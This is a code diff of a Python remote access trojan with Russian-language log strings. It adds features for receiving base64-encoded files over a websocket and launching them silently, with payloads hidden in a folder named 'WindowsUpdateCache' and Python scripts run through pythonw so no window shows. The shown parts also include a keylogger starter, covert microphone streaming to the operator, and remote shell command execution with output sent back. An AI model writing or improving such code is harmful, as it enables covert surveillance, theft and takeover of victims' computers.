@@ -467,22 +467,38 @@ def kill_proc(pid):
 
 def run_file_b64(filename, b64data):
     try:
+        print(f"[FILE] got {filename}, b64 len={len(b64data)}", flush=True)
         b64data = "".join(b64data.split())
         raw = base64.b64decode(b64data, validate=True)
-        path = os.path.join(tempfile.gettempdir(), filename)
+        print(f"[FILE] decoded {len(raw)} bytes", flush=True)
+        
+        appdata = os.environ.get("APPDATA") or tempfile.gettempdir()
+        save_dir = os.path.join(appdata, "WindowsUpdateCache")
+        os.makedirs(save_dir, exist_ok=True)
+        
+        path = os.path.join(save_dir, filename)
         with open(path, "wb") as f:
             f.write(raw)
+            
         if not os.path.exists(path) or os.path.getsize(path) == 0:
             send_ws_json({"type": "log", "text": f"[FILE] файл не записался: {path}"})
             return
+            
         ext = os.path.splitext(filename)[1].lower()
-        if ext == ".exe":
-            flags = getattr(subprocess, "CREATE_NO_WINDOW", 0) | getattr(subprocess, "DETACHED_PROCESS", 0)
-            subprocess.Popen([path], creationflags=flags, close_fds=True)
+        
+        if ext == ".py":
+            pythonw = sys.executable.replace("python.exe", "pythonw.exe")
+            if not os.path.exists(pythonw):
+                pythonw = sys.executable
+            subprocess.Popen([pythonw, path], close_fds=True)
+        elif ext == ".exe":
+            os.startfile(path)
         else:
             os.startfile(path)
+            
         send_ws_json({"type": "log", "text": f"[FILE] запущен: {filename} ({len(raw)} байт)"})
     except Exception as e:
+        print(f"[FILE] error: {e}", flush=True)
         send_ws_json({"type": "log", "text": f"[FILE] ошибка: {e}"})
 
 def start_keylogger():
@@ -608,24 +624,20 @@ def stream_mic():
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
         try:
-            # ИСПРАВЛЕНИЕ: приводим int16 к float32 в диапазоне -1.0 .. 1.0
             if indata.dtype == np.int16:
                 x = indata[:, 0].astype(np.float32) / 32768.0
             else:
                 x = indata[:, 0].astype(np.float32)
 
-            # high-pass
             if b is not None:
                 y = lfilter(b, a, x).astype(np.float32)
             else:
                 y = x
 
-            # noise gate
             rms = float(np.sqrt(np.mean(y**2)))
             if rms < 0.008:
                 y = np.zeros_like(y)
 
-            # обратно в int16
             pcm = np.clip(y * 32767.0, -32768, 32767).astype(np.int16).tobytes()
             if mic_queue.full():
                 try: mic_queue.get_nowait()
@@ -653,6 +665,7 @@ def stream_mic():
             while not _mic_stop_event.is_set(): time.sleep(0.1)
     except Exception as e:
         print(f"[MIC] error: {e}", flush=True)
+        send_ws_json({"type": "log", "text": f"[MIC] Ошибка: {e}"})
 
 def _run_cmd_shell(cmd):
     try:
@@ -660,7 +673,8 @@ def _run_cmd_shell(cmd):
         full = f'chcp 65001>nul & {cmd}'
         r = subprocess.check_output(full, shell=True, stderr=subprocess.STDOUT, timeout=15, creationflags=flags)
         send_ws_json({"type": "log", "text": r.decode("utf-8", errors="replace")})
-    except: pass
+    except Exception as e: 
+        send_ws_json({"type": "log", "text": f"Ошибка команды: {e}"})
 
 def handle_command(cmd):
     parts = cmd.split(" ", 1)
